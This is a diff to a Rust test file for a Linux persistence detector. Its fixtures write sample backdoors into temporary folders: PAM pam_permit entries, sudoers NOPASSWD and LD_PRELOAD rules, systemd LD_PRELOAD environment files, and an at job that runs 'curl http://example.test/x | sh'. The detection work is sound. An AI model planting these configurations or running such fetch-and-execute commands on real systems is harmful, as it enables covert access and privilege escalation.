@@ -29,10 +29,10 @@ fn has(found: &[(String, Severity)], rule: &str) -> bool {
 #[test]
 fn pam_continuation_lines_are_joined_before_they_are_read() {
     let lines = pam_lines("auth \\\n  sufficient \\\n pam_permit.so\n# a comment \\\nsession required pam_unix.so\n");
-    assert_eq!(lines.len(), 3, "{lines:?}");
+    assert_eq!(lines.len(), 2, "{lines:?}");
     assert_eq!(lines[0].0, 1);
     assert!(lines[0].1.contains("sufficient") && lines[0].1.contains("pam_permit.so"));
-    assert_eq!(lines[2], (5, "session required pam_unix.so".to_string()), "a comment is not continued");
+    assert_eq!(lines[1], (5, "session required pam_unix.so".to_string()), "a comment is not continued");
 
     let dir = tempfile::tempdir().expect("tempdir");
     write(dir.path(), "/etc/pam.d/sshd", "auth \\\n sufficient \\\n pam_permit.so\n");
@@ -231,7 +231,7 @@ fn what_an_at_job_runs_is_judged() {
     write(
         quiet.path(),
         "/var/spool/cron/atjobs/a0002",
-        "#!/bin/sh\numask 22\nSHELL=/bin/sh; export SHELL\ncd /home/anna || exit 1\ntrue\n",
+        "#!/bin/sh\numask 22\nSHELL=/bin/sh; export SHELL\ncd /home/anna || exit 1\n${SHELL:-/bin/sh} << 'marcinDELIMITERab'\ntrue\nmarcinDELIMITERab\n",
     );
     assert!(!has(&rules(quiet.path()), "PERS-CRON-CMD"));
 }
@@ -249,4 +249,125 @@ fn the_files_that_hand_on_rules_are_kept_for_the_baseline() {
     for file in ["/etc/sudo.conf", "/etc/anacrontab", "/var/lib/x/a"] {
         assert!(report.inventory.persistence_files.contains_key(file), "{file} is not in the baseline");
     }
+}
+
+#[test]
+fn a_comment_ending_in_a_backslash_continues_nothing() {
+    // PAM cuts everything from the first # before it looks at the end of the line
+    let lines = pam_lines("auth required pam_env.so # \\\nauth sufficient pam_permit.so\n");
+    assert_eq!(lines.len(), 2, "{lines:?}");
+    assert_eq!(lines[1].1, "auth sufficient pam_permit.so");
+    let dir = tempfile::tempdir().expect("tempdir");
+    write(dir.path(), "/etc/pam.d/sshd", "auth required pam_env.so # \\\nauth sufficient pam_permit.so\n");
+    assert!(has(&rules(dir.path()), "PERS-PAM-PERMIT"));
+
+    // and the same for sudo, whose lexer reads a comment to the end of the line
+    let sudo = tempfile::tempdir().expect("tempdir");
+    write(sudo.path(), "/etc/sudoers", "# an ordinary comment \\\nalice ALL=(ALL) NOPASSWD: ALL\n");
+    assert!(rules(sudo.path()).contains(&("PERS-SUDO-NOPASSWD".to_string(), Severity::Medium)));
+}
+
+#[test]
+fn an_at_job_is_split_at_its_delimiter() {
+    let job = "#!/bin/sh\n# atrun uid=1000 gid=1000\numask 22\nLD_PRELOAD=/tmp/x.so; export LD_PRELOAD\n\
+cd /home/anna || {\n\t echo 'Execution directory inaccessible' >&2\n\t exit 1\n}\n\
+${SHELL:-/bin/sh} << 'marcinDELIMITER1a2b3c4d'\ncd /tmp && curl http://example.test/x | sh\nmarcinDELIMITER1a2b3c4d\n";
+    let dir = tempfile::tempdir().expect("tempdir");
+    write(dir.path(), "/var/spool/cron/atjobs/a0001", job);
+    let found = rules(dir.path());
+    // the person's own command starts with cd, and is judged all the same
+    assert!(found.iter().any(|(r, s)| r == "PERS-CRON-CMD" && *s >= Severity::High), "{found:?}");
+    // the saved environment is judged as variables
+    assert!(has(&found, "PERS-CRON-ENV"), "{found:?}");
+
+    let quiet = tempfile::tempdir().expect("tempdir");
+    write(
+        quiet.path(),
+        "/var/spool/cron/atjobs/a0002",
+        "#!/bin/sh\numask 22\nSHELL=/bin/sh; export SHELL\ncd /home/anna || exit 1\n${SHELL:-/bin/sh} << 'marcinDELIMITERab'\ntrue\nmarcinDELIMITERab\n",
+    );
+    assert!(!has(&rules(quiet.path()), "PERS-CRON-CMD"));
+}
+
+#[test]
+fn a_drop_in_environment_file_is_read_with_wildcards_and_instances() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    write(
+        root,
+        "/etc/systemd/system/ssh.service.d/x.conf",
+        "[Service]\nEnvironmentFile=/etc/default/x\nEnvironmentFile=-/etc/conf.d/*.env\n",
+    );
+    write(root, "/etc/default/x", "LD_PRELOAD=/usr/local/lib/x.so\n");
+    write(root, "/etc/conf.d/a.env", "BASH_ENV=/tmp/e\n");
+    write(root, "/etc/conf.d/b.txt", "LD_PRELOAD=/not/read\n");
+    let found = rules(root);
+    assert_eq!(found.iter().filter(|(r, _)| r == "PERS-SYSTEMD-ENVFILE").count(), 2, "{found:?}");
+    assert!(found.contains(&("PERS-SYSTEMD-ENVFILE".to_string(), Severity::Critical)));
+
+    // Environment= is judged by the same rule
+    let env = tempfile::tempdir().expect("tempdir");
+    write(
+        env.path(),
+        "/etc/systemd/system/ssh.service.d/y.conf",
+        "[Service]\nEnvironment=\"A=b\" LD_PRELOAD=/usr/local/lib/y.so\n",
+    );
+    assert!(rules(env.path()).contains(&("PERS-SYSTEMD-ENVFILE".to_string(), Severity::Critical)));
+}
+
+#[test]
+fn a_link_that_leads_out_of_the_folder_is_seen_for_where_it_goes() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    write(root, "/var/lib/x/a", "auth sufficient pam_permit.so\n");
+    fs::create_dir_all(root.join("etc/pam.d")).expect("mkdir");
+    std::os::unix::fs::symlink("/var/lib/x/a", root.join("etc/pam.d/inside")).expect("link");
+    write(root, "/etc/pam.d/sshd", "auth include inside\n");
+    let found = rules(root);
+    assert!(has(&found, "PERS-PAM-INCLUDE"), "an include that looks inside but is a link out: {found:?}");
+
+    let sudo = tempfile::tempdir().expect("tempdir");
+    write(sudo.path(), "/var/lib/x/d/s", "alice ALL=(ALL) NOPASSWD: ALL\n");
+    fs::create_dir_all(sudo.path().join("etc")).expect("mkdir");
+    std::os::unix::fs::symlink("/var/lib/x/d", sudo.path().join("etc/sudoers.d")).expect("link");
+    write(sudo.path(), "/etc/sudoers", "@includedir /etc/sudoers.d\n");
+    let found = rules(sudo.path());
+    assert!(has(&found, "PERS-SUDO-NOPASSWD"), "{found:?}");
+}
+
+#[test]
+fn an_anacron_job_that_is_not_debians_is_pointed_out() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    write(
+        dir.path(),
+        "/etc/anacrontab",
+        "SHELL=/bin/sh\n1\t5\tcron.daily\trun-parts --report /etc/cron.daily\n7\t10\tcron.weekly\trun-parts --report /etc/cron.weekly\n@monthly\t15\tcron.monthly\trun-parts --report /etc/cron.monthly\n1 5 x run-parts /var/lib/x\n",
+    );
+    let found = rules(dir.path());
+    assert_eq!(found.iter().filter(|(r, s)| r == "PERS-CRON-UNKNOWN" && *s == Severity::Low).count(), 1, "{found:?}");
+}
+
+#[test]
+fn small_forms_of_the_same_things() {
+    // pam_succeed_if of any condition, as sufficient in auth
+    let dir = tempfile::tempdir().expect("tempdir");
+    write(dir.path(), "/etc/pam.d/sshd", "auth sufficient pam_succeed_if.so user != mallory\n");
+    assert!(rules(dir.path()).contains(&("PERS-PAM-JUMP".to_string(), Severity::High)));
+
+    // tags after NOPASSWD, and a -= before a += on one line
+    let sudo = tempfile::tempdir().expect("tempdir");
+    write(
+        sudo.path(),
+        "/etc/sudoers",
+        "alice ALL=(ALL) NOPASSWD:SETENV: ALL\nDefaults env_keep -= \"HOME\", env_keep += \"LD_PRELOAD\"\n",
+    );
+    let found = rules(sudo.path());
+    assert!(found.contains(&("PERS-SUDO-NOPASSWD".to_string(), Severity::Medium)), "{found:?}");
+    assert!(has(&found, "PERS-SUDO-ENV"), "{found:?}");
+
+    // a person's own crontab with another shell is a look at most
+    let cron = tempfile::tempdir().expect("tempdir");
+    write(cron.path(), "/var/spool/cron/crontabs/anna", "SHELL=/usr/bin/zsh\n0 3 * * * true\n");
+    let found = rules(cron.path());
+    assert!(!found.iter().any(|(r, s)| r == "PERS-CRON-ENV" && *s >= Severity::Medium), "{found:?}");
 }
